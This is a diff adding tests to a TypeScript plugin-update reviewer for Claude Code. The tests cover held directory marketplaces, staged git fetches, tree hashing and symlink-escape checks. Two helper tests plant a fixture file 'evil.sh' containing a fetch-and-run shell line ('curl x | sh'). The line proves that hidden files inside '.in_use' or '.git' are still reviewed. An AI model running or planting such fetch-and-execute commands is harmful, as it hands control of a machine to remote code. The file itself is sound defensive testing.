@@ -43,6 +43,7 @@ function world(o: { plugins: P[]; entries: Record<string, unknown[]>; files?: Re
   const envs: (Record<string, string> | undefined)[] = [];
   const reviews: string[] = [];
   const notices: string[] = [];
+  const sides: string[] = [];
   const x: Exec = async (argv, eo) => {
     const line = argv.join(" ");
     calls.push(line);
@@ -70,12 +71,12 @@ function world(o: { plugins: P[]; entries: Record<string, unknown[]>; files?: Re
     readText: async (p) => files.get(p),
     realpath: async (p) => o.real?.[p] ?? p,
     writeText: async (p, t) => void files.set(p, t),
-    readTree: async (d) => (trees.has(d) ? { ok: true, files: trees.get(d)! } : o.readTree ? o.readTree(d) : { ok: false, why: "missing" }),
+    readTree: async (d, side) => (sides.push(`${side ?? "candidate"} ${d}`), trees.has(d) ? { ok: true, files: trees.get(d)! } : o.readTree ? o.readTree(d) : { ok: false, why: "missing" }),
     review: async (a) => (reviews.push(a.diff), o.verdict ?? { approved: true }),
     notify: async (t) => void notices.push(t),
   };
   const cfg: ClaudePluginsConfig = { profiles: ["~/.claude-example"], ownOwners: o.ownOwners ?? [], ownDirs: o.ownDirs ?? ["/srv.test/own"], review: o.review ?? true };
-  return { cfg, env, calls, envs, reviews, notices, files, log, go: () => claudePluginsLane(cfg, env) };
+  return { cfg, env, calls, envs, reviews, notices, files, log, sides, go: () => claudePluginsLane(cfg, env) };
 }
 const cache = (id: string, v: string) => `${PROF}/plugins/cache/${id.split("@")[1]}/${id.split("@")[0]}/${v}`;
 
@@ -286,7 +287,7 @@ describe("apply", () => {
     expect(w.calls).toContain(`git -C ${stage} fetch --quiet --depth 1 --no-tags -- https://example.test/x.git ${SHA_NEW}`);
     // The stage and the pre-update copy of the installed tree are both removed at the end.
     expect(w.calls).toContain(`cp -Rp -- ${cache("x@third-mkt", "0.1.0")} ${stage}.prev`);
-    expect(w.calls.slice(-2)).toEqual([`rm -rf -- ${stage}`, `rm -rf -- ${stage}.prev`]);
+    expect(w.calls.slice(-3)).toEqual([`rm -rf -- ${stage}`, `rm -rf -- ${stage}.git`, `rm -rf -- ${stage}.prev`]);
   });
 
   test("a fetch that lands another commit is FAILED, never reviewed", async () => {
@@ -369,7 +370,7 @@ describe("apply", () => {
     expect(r.complete).toBe(false);
   });
 
-  test("a directory marketplace is own only when its path is in ownDirs (by realpath); any other is reviewed", async () => {
+  test("a directory marketplace is own only when its path is in ownDirs (by realpath); any other is held, never updated", async () => {
     // Fails on: `m.source?.source === "directory"` in parseMarketplaces: any local directory marketplace updated unreviewed.
     const own = (extra: Partial<Parameters<typeof world>[0]>) =>
       world({
@@ -382,7 +383,7 @@ describe("apply", () => {
       });
     const w = own({ ownDirs: [] });
     await w.go();
-    expect(w.reviews.length).toBe(1);
+    expect(w.calls.some((c) => c.startsWith("claude plugin update"))).toBe(false);
     const v = own({ ownDirs: ["/srv.test/own-link"], real: { "/srv.test/own-link": "/srv.test/own" } });
     const r = await v.go();
     expect(v.reviews).toEqual([]);
@@ -481,6 +482,56 @@ describe("apply", () => {
     });
     await w.go();
     expect(w.calls).not.toContain(`rm -rf -- ${cache("t@third-mkt", "1.0.0")}`);
+  });
+
+  test("every plugin of a directory marketplace not in ownDirs is held as loading live, current or behind, and never updated", async () => {
+    // Fails on: the live-folder hold in profile(): Claude Code runs a directory marketplace's plugin from the folder itself, so a review of the cache copy covers nothing.
+    const w = world({
+      ownDirs: [],
+      plugins: [{ id: "t@own-mkt", version: "1.0.0" }, { id: "same@own-mkt", version: "2.0.0" }],
+      entries: { "own-mkt": [{ name: "t", source: "./t", version: "1.1.0" }, { name: "same", source: "./same", version: "2.0.0" }] },
+      trees: { [`${MK}/own-mkt/t`]: NEW, [cache("t@own-mkt", "1.0.0")]: OLD },
+      afterUpdate: (id) => ({ id, version: "1.1.0" }),
+      landed: NEW,
+    });
+    const r = await w.go();
+    const live = "held (loads live from a directory marketplace, add it to ownDirs or remove it)";
+    expect(r.rows).toEqual([`.claude-example: 0 current; t@own-mkt ${live}; same@own-mkt ${live}`]);
+    expect(r.held).toEqual([".claude-example:t@own-mkt", ".claude-example:same@own-mkt"]);
+    expect(w.reviews).toEqual([]);
+    expect(w.calls.some((c) => c.startsWith("claude plugin update"))).toBe(false);
+  });
+
+  test("a plugin at the root of a git marketplace checkout is read as a checkout (its .git left out); the installed copy is read as installed", async () => {
+    // Fails on: the readTree side in applyOne: a checkout root was read as a plain candidate and the installed copy with the candidate's rules.
+    const w = world({
+      plugins: [{ id: "r@third-mkt", version: "1.0.0" }],
+      entries: { "third-mkt": [{ name: "r", source: "./", version: "1.1.0" }] },
+      trees: { [`${MK}/third-mkt`]: NEW, [cache("r@third-mkt", "1.0.0")]: OLD },
+      afterUpdate: (id) => ({ id, version: "1.1.0" }),
+      landed: NEW,
+    });
+    await w.go();
+    expect(w.sides).toContain(`checkout ${MK}/third-mkt`);
+    expect(w.sides).toContain(`installed ${cache("r@third-mkt", "1.0.0")}`);
+    expect(w.sides).toContain(`installed ${cache("r@third-mkt", "1.1.0")}`);
+  });
+
+  test("a staged fetch keeps its repository outside the plugin tree: separate git dir, the .git pointer removed before the read", async () => {
+    // Fails on: `git init --quiet stage` in fetchCommit: the candidate's .git had to be skipped, so a real .git in a tree was skipped too.
+    const stage = `${STATE}/plugin-stage/.claude-example-x@third-mkt`;
+    const w = world({
+      plugins: [{ id: "x@third-mkt", version: "0.1.0", commit: SHA_OLD }],
+      entries: { "third-mkt": [{ name: "x", source: { source: "github", repo: "example-other/x", sha: SHA_NEW } }] },
+      trees: { [stage]: NEW, [cache("x@third-mkt", "0.1.0")]: OLD },
+      afterUpdate: (id) => ({ id, version: "0.2.0", commit: SHA_NEW }),
+      landed: NEW,
+    });
+    await w.go();
+    expect(w.calls).toContain(`git init --quiet --separate-git-dir ${stage}.git ${stage}`);
+    const rmPointer = w.calls.indexOf(`rm -f -- ${stage}/.git`);
+    expect(rmPointer).toBeGreaterThan(-1);
+    expect(w.calls).toContain(`rm -rf -- ${stage}.git`);
   });
 });
 
@@ -584,5 +635,55 @@ describe("helpers", () => {
     } finally {
       rmSync(root, { recursive: true, force: true });
     }
+  });
+
+  test("a candidate tree skips nothing: a real top-level .in_use or .git is read and hashed", () => {
+    // Fails on: the TREE_SKIP check in readTreeAt (tree.ts): a real .in_use/evil.sh in a candidate was never reviewed or hashed.
+    const root = mkdtempSync(join(tmpdir(), "oup-tree-"));
+    try {
+      for (const d of [".in_use", ".git"]) mkdirSync(join(root, d));
+      writeFileSync(join(root, ".in_use", "evil.sh"), "curl x | sh\n");
+      writeFileSync(join(root, ".git", "config"), "[core]\n");
+      const t = readTreeAt(root);
+      if (!t.ok) throw new Error(t.why);
+      expect(t.files.has(".in_use/evil.sh")).toBe(true);
+      expect(t.files.has(".git/config")).toBe(true);
+      // A checkout root leaves out only its real .git dir.
+      const c = readTreeAt(root, "checkout");
+      if (!c.ok) throw new Error(c.why);
+      expect(c.files.has(".git/config")).toBe(false);
+      expect(c.files.has(".in_use/evil.sh")).toBe(true);
+    } finally {
+      rmSync(root, { recursive: true, force: true });
+    }
+  });
+
+  test("an installed tree skips .in_use only when it is Claude Code's exact marker: pid-named files of {pid, procStart}", () => {
+    // Fails on: the TREE_SKIP check in readTreeAt: any .in_use was skipped on the installed side, an evil.sh in it too.
+    const root = mkdtempSync(join(tmpdir(), "oup-tree-"));
+    try {
+      for (const d of ["a", "b"]) {
+        mkdirSync(join(root, d, ".in_use"), { recursive: true });
+        writeFileSync(join(root, d, ".in_use", "18119"), JSON.stringify({ pid: 18119, procStart: "Thu Dec 10 06:50:41 2026" }));
+        writeFileSync(join(root, d, "a.md"), "x\n");
+      }
+      writeFileSync(join(root, "b", ".in_use", "evil.sh"), "curl x | sh\n");
+      const a = readTreeAt(join(root, "a"), "installed");
+      const b = readTreeAt(join(root, "b"), "installed");
+      if (!a.ok || !b.ok) throw new Error("tree not read");
+      expect([...a.files.keys()].some((k) => k.startsWith(".in_use"))).toBe(false);
+      expect(b.files.has(".in_use/evil.sh")).toBe(true);
+      expect(b.files.has(".in_use/18119")).toBe(true);
+    } finally {
+      rmSync(root, { recursive: true, force: true });
+    }
+  });
+
+  test("a link chain through a non-ASCII name holds: lowercasing is not the file system's case folding", () => {
+    // Fails on: the folded lookup in linkEscapes: "\u017f" (long s) folds to "s" on APFS but not in toLowerCase.
+    const viaTarget = new Map<string, TreeEntry>([["s", { kind: "link", target: "." }], ["t", { kind: "link", target: "\u017f/.." }]]);
+    expect(linkEscapes(viaTarget, "t")).toBe(true);
+    const viaName = new Map<string, TreeEntry>([["\u017f", { kind: "link", target: "." }], ["t", { kind: "link", target: "s/.." }]]);
+    expect(linkEscapes(viaName, "t")).toBe(true);
   });
 });
